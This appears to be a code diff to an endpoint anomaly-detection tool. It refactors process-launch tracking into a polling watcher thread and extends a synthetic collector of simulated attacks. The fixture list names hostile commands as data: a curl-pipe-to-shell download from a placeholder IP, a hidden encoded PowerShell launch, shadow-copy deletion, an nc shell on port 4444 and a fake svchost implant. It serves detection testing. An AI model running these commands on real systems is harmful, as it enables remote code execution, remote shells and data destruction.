@@ -11,6 +11,7 @@ from sklearn.ensemble import IsolationForest
 
 from tems.collector import FEATURES, BaseCollector, Endpoint, Listener, ProcessEvent, Sample
 from tems.detector import BaseDetector
+from tems.launches import DEFAULT_INTERVAL, LaunchWatcher
 from tems.plugins.registry import register_collector, register_detector
 from tems.sanitize import clean
 
@@ -19,8 +20,6 @@ MAX_ENDPOINTS = 256
 #: At most this many process launches and listeners are reported per sample.
 MAX_PROCESS_EVENTS = 64
 MAX_LISTENERS = 128
-#: Command lines are cut to this length (they feed regular expressions and logs).
-MAX_CMDLINE = 1024
 
 
 @register_collector("system")
@@ -33,16 +32,31 @@ class SystemCollector(BaseCollector):
     processes started since the previous sample (name, parent, path, command
     line, user) and the listening TCP ports, for behavior rules.
 
+    Launches are found by a :class:`~tems.launches.LaunchWatcher` that polls
+    the process table every ``launch_interval`` seconds on its own thread, so
+    short-lived processes (a one-shot command between two samples) are seen.
+
     Args:
         track_processes: Find the busiest process each sample (one pass over
             the process table). Disable on very constrained devices.
         track_launches: Report process launches and listening ports.
+        launch_interval: Seconds between process-table polls for launches;
+            0 polls only once per sample (no thread).
+        hash_executables: Add each launched executable's SHA-256.
     """
 
-    def __init__(self, track_processes: bool = True, track_launches: bool = True) -> None:
-        """Take initial counter readings so the first sample has valid deltas."""
+    def __init__(
+        self,
+        track_processes: bool = True,
+        track_launches: bool = True,
+        launch_interval: float = DEFAULT_INTERVAL,
+        hash_executables: bool = True,
+    ) -> None:
+        """Take initial readings; processes already running are not launches."""
         import psutil  # imported lazily so tests don't need host access
 
+        if launch_interval < 0:
+            raise ValueError("launch_interval must be >= 0")
         self._psutil = psutil
         self.track_processes = track_processes
         self._last_net = psutil.net_io_counters()
@@ -50,11 +64,9 @@ class SystemCollector(BaseCollector):
         self._procs: dict[int, Any] = {}
         self._names: dict[int, str | None] = {}
         self.track_launches = track_launches
-        #: (pid, create time) of every process seen, so launches can be told apart
-        #: from processes that already ran (and from reused PIDs).
-        self._known: set[tuple[int, float]] = set()
+        self.launches: LaunchWatcher | None = None
         if track_launches:
-            self._new_processes()  # processes already running are not launches
+            self.launches = LaunchWatcher(psutil, launch_interval, hash_executables).start()
         psutil.cpu_percent(interval=None)  # prime the CPU counter
         if track_processes:
             self._busiest_process()  # prime per-process CPU counters
@@ -94,7 +106,8 @@ class SystemCollector(BaseCollector):
                 for c in connections
                 if c.status == listen and c.laddr
             )[:MAX_LISTENERS]
-            started = self._new_processes()
+            if self.launches is not None:
+                started = self.launches.drain(MAX_PROCESS_EVENTS)
         return Sample(
             timestamp=time.time(),
             features=features,
@@ -104,63 +117,10 @@ class SystemCollector(BaseCollector):
             listeners=listeners,
         )
 
-    def _new_processes(self) -> tuple[ProcessEvent, ...]:
-        """Processes that appeared since the previous call, with their details.
-
-        A process is identified by PID *and* creation time, so a reused PID is a
-        new process. Details are read once, when the process is first seen; a
-        process that exits before it can be read is skipped.
-        """
-        ps = self._psutil
-        current: set[tuple[int, float]] = set()
-        events: list[ProcessEvent] = []
-        for proc in ps.process_iter(["pid", "create_time"]):
-            info = proc.info
-            key = (int(info["pid"]), float(info.get("create_time") or 0.0))
-            current.add(key)
-            if key in self._known or len(events) >= MAX_PROCESS_EVENTS:
-                continue
-            event = self._describe(proc, key)
-            if event is not None:
-                events.append(event)
-        first_call = not self._known
-        self._known = current
-        alive = {pid for pid, _ in current}  # parent names of exited PIDs must not linger
-        self._names = {pid: n for pid, n in self._names.items() if pid in alive}
-        return () if first_call else tuple(events)
-
-    def _describe(self, proc: Any, key: tuple[int, float]) -> ProcessEvent | None:
-        ps = self._psutil
-        try:
-            with proc.oneshot():
-                name = proc.name()
-                ppid = proc.ppid()
-                try:
-                    exe = proc.exe()
-                except (ps.AccessDenied, ps.ZombieProcess, OSError):
-                    exe = ""
-                try:
-                    cmdline = " ".join(proc.cmdline())
-                except (ps.AccessDenied, ps.ZombieProcess, OSError):
-                    cmdline = ""
-                try:
-                    user = proc.username()
-                except (ps.AccessDenied, KeyError, OSError):
-                    user = None
-        except (ps.NoSuchProcess, ps.AccessDenied, ps.ZombieProcess, OSError):
-            return None
-        parent = self._process_name(ppid) if ppid else None
-        # Everything here is attacker-controlled: neutralise and cap it.
-        return ProcessEvent(
-            pid=key[0],
-            name=clean(name, 128),
-            ppid=ppid,
-            parent_name=parent,
-            exe=clean(exe, 512) or None,
-            cmdline=clean(cmdline, MAX_CMDLINE),
-            user=clean(user, 128) if user else None,
-            create_time=key[1],
-        )
+    def close(self) -> None:
+        """Stop the launch watcher thread."""
+        if self.launches is not None:
+            self.launches.stop()
 
     def _process_name(self, pid: int | None) -> str | None:
         if not pid:
@@ -253,13 +213,16 @@ class SyntheticCollector(BaseCollector):
     ATTACK_IP = "203.0.113.7"
     #: Listening ports of the simulated host: (port, process).
     BENIGN_LISTENERS: ClassVar[tuple[tuple[int, str], ...]] = ((22, "sshd"), (443, "nginx"))
-    #: Malicious launches for ``behavior_rate``: (name, parent, cmdline, listen port).
-    ATTACK_LAUNCHES: ClassVar[tuple[tuple[str, str, str, int | None], ...]] = (
-        ("sh", "nginx", "sh -c curl -s http://203.0.113.7/x.sh | sh", None),
+    #: Malicious launches for ``behavior_rate``: (name, parent, cmdline, listen port, exe).
+    ATTACK_LAUNCHES: ClassVar[tuple[tuple[str, str, str, int | None, str | None], ...]] = (
+        ("sh", "nginx", "sh -c curl -s http://203.0.113.7/x.sh | sh", None, "/bin/sh"),
         ("powershell.exe", "WINWORD.EXE", "powershell.exe -nop -w hidden -enc " + "SQBFAFgA" * 6,
-         None),
-        ("vssadmin.exe", "cmd.exe", "vssadmin.exe delete shadows /all /quiet", None),
-        ("nc", "bash", "nc -lvp 4444 -e /bin/sh", 4444),
+         None, None),
+        ("vssadmin.exe", "cmd.exe", "vssadmin.exe delete shadows /all /quiet", None, None),
+        ("nc", "bash", "nc -lvp 4444 -e /bin/sh", 4444, "/usr/bin/nc"),
+        # A renamed implant posing as a Windows service host.
+        ("svchost.exe", "explorer.exe", "svchost.exe -k netsvcs", None,
+         "C:\\Users\\Public\\svchost.exe"),
     )  # fmt: skip
     BEACON_IP = "198.51.100.23"
     BEACON_PROCESS = "svc-telemetry"
@@ -326,12 +289,12 @@ class SyntheticCollector(BaseCollector):
                 endpoints.append(Endpoint(self.BEACON_IP, 443, None, self.BEACON_PROCESS))
             if self._behavior_rng.random() < self.behavior_rate:
                 index = int(self._behavior_rng.integers(len(self.ATTACK_LAUNCHES)))
-                name, parent, cmdline, port = self.ATTACK_LAUNCHES[index]
+                name, parent, cmdline, port, exe = self.ATTACK_LAUNCHES[index]
                 self._next_pid += 1
                 started.append(
                     ProcessEvent(
                         pid=self._next_pid, name=name, ppid=self._next_pid - 1000,
-                        parent_name=parent, cmdline=cmdline, create_time=self._t,
+                        parent_name=parent, exe=exe, cmdline=cmdline, create_time=self._t,
                     )
                 )  # fmt: skip
                 if port is not None:
